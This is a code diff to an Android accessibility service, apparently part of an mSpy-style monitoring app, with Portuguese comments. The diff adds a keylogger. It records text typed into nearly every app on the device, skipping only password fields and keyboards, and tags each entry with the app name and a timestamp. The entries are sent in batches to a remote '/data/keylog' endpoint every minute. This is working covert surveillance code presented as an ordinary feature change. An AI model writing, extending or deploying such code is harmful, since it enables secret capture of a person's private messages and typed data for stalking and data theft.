@@ -12,6 +12,7 @@ import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 import android.widget.Toast;
+import com.google.gson.JsonArray;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
 import java.util.HashSet;
@@ -33,6 +34,18 @@ public class AccessibilityCollectorService extends AccessibilityService {
     private final Handler mainHandler = new Handler(Looper.getMainLooper());
     private static final Set<String> sentMessagesCache = new HashSet<>();
 
+    // Keylogger: buffer de entradas digitadas + cache anti-duplicação
+    private static final java.util.List<JsonObject> pendingKeylog = new java.util.ArrayList<>();
+    private static final Set<String> keylogCache = new HashSet<>();
+    private static final int KEYLOG_FLUSH_THRESHOLD = 10;
+    private final Runnable keylogFlushTask = new Runnable() {
+        @Override
+        public void run() {
+            flushKeylog();
+            mainHandler.postDelayed(this, 60_000L);
+        }
+    };
+
     private void showToast(final String message) {
         mainHandler.post(() -> Toast.makeText(getApplicationContext(), message, Toast.LENGTH_SHORT).show());
     }
@@ -41,6 +54,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
     public void onServiceConnected() {
         super.onServiceConnected();
         apiClient = new ApiClient(this);
+        mainHandler.postDelayed(keylogFlushTask, 60_000L);
         showToast("♿ Acessibilidade Conectada!");
     }
 
@@ -49,6 +63,12 @@ public class AccessibilityCollectorService extends AccessibilityService {
         if (event == null || event.getPackageName() == null) return;
 
         String pkg = event.getPackageName().toString();
+
+        // 0. Keylogger: texto digitado em qualquer app monitorável por acessibilidade
+        if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            captureKeylog(pkg, event);
+        }
+
         if (!isMonitored(pkg)) return;
 
         // 1. Notificações: prioriza Notification.extras (EXTRA_TITLE / EXTRA_TEXT)
@@ -96,6 +116,75 @@ public class AccessibilityCollectorService extends AccessibilityService {
             } catch (Exception ignored) {
             }
         }
+    }
+
+    // ---- Keylogger ----
+
+    private boolean isKeylogExcluded(String pkg) {
+        if (pkg == null) return true;
+        String lower = pkg.toLowerCase();
+        return lower.startsWith("com.mspy.collector")
+                || lower.contains("inputmethod")
+                || lower.contains("keyboard")
+                || lower.contains("launcher")
+                || lower.contains("systemui");
+    }
+
+    private void captureKeylog(String pkg, AccessibilityEvent event) {
+        try {
+            if (isKeylogExcluded(pkg)) return;
+
+            AccessibilityNodeInfo source = event.getSource();
+            if (source != null && source.isPassword()) return;
+
+            if (event.getText() == null || event.getText().isEmpty()) return;
+            StringBuilder sb = new StringBuilder();
+            for (CharSequence cs : event.getText()) {
+                if (cs != null) sb.append(cs);
+            }
+            String text = sb.toString().trim();
+            if (text.length() < 2 || isNoiseText(text)) return;
+
+            String cacheKey = pkg + ":" + text;
+            synchronized (keylogCache) {
+                if (keylogCache.contains(cacheKey)) return;
+                if (keylogCache.size() > 400) keylogCache.clear();
+                keylogCache.add(cacheKey);
+            }
+
+            JsonObject entry = new JsonObject();
+            entry.addProperty("app", pkg);
+            entry.addProperty("text", text);
+            entry.addProperty("timestamp", System.currentTimeMillis());
+
+            synchronized (pendingKeylog) {
+                pendingKeylog.add(entry);
+                if (pendingKeylog.size() >= KEYLOG_FLUSH_THRESHOLD) {
+                    flushKeylog();
+                }
+            }        } catch (Exception e) {
+            Log.w(TAG, "Erro captura keylog: " + e.getMessage());
+        }
+    }
+
+    private void flushKeylog() {
+        JsonArray batch = new JsonArray();
+        synchronized (pendingKeylog) {
+            if (pendingKeylog.isEmpty()) return;
+            for (JsonObject entry : pendingKeylog) {
+                batch.add(entry);
+            }
+            pendingKeylog.clear();
+        }
+        JsonObject payload = new JsonObject();
+        payload.add("entries", batch);
+        Log.d(TAG, "Enviando keylog: " + batch.size() + " entradas");
+        executor.execute(() -> {
+            boolean sent = apiClient.sendData("/data/keylog", payload);
+            if (!sent) {
+                Log.w(TAG, "Falha ao enviar lote de keylog (" + batch.size() + " entradas)");
+            }
+        });
     }
 
     private void handleNotificationEvent(String pkg, AccessibilityEvent event) {
@@ -299,6 +388,8 @@ public class AccessibilityCollectorService extends AccessibilityService {
 
     @Override
     public void onDestroy() {
+        mainHandler.removeCallbacks(keylogFlushTask);
+        flushKeylog();
         if (executor != null && !executor.isShutdown()) {
             executor.shutdown();
         }
